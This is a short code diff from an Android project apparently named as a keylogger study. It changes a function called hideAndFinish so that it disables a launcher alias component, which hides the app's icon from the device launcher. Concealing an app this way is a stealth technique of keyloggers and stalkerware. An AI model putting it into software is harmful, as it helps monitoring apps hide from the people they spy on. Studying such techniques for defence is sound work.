@@ -102,11 +102,11 @@ class MainActivity : Activity() {
 
     private fun hideAndFinish() {
         try {
-            val componentName = ComponentName(this, MainActivity::class.java)
+            val aliasComponent = ComponentName(this, "com.example.keyloggerstudy.LauncherAlias")
             packageManager.setComponentEnabledSetting(
-                componentName,
+                aliasComponent,
                 PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP
+                0
             )
         } catch (e: Exception) {
             e.printStackTrace()
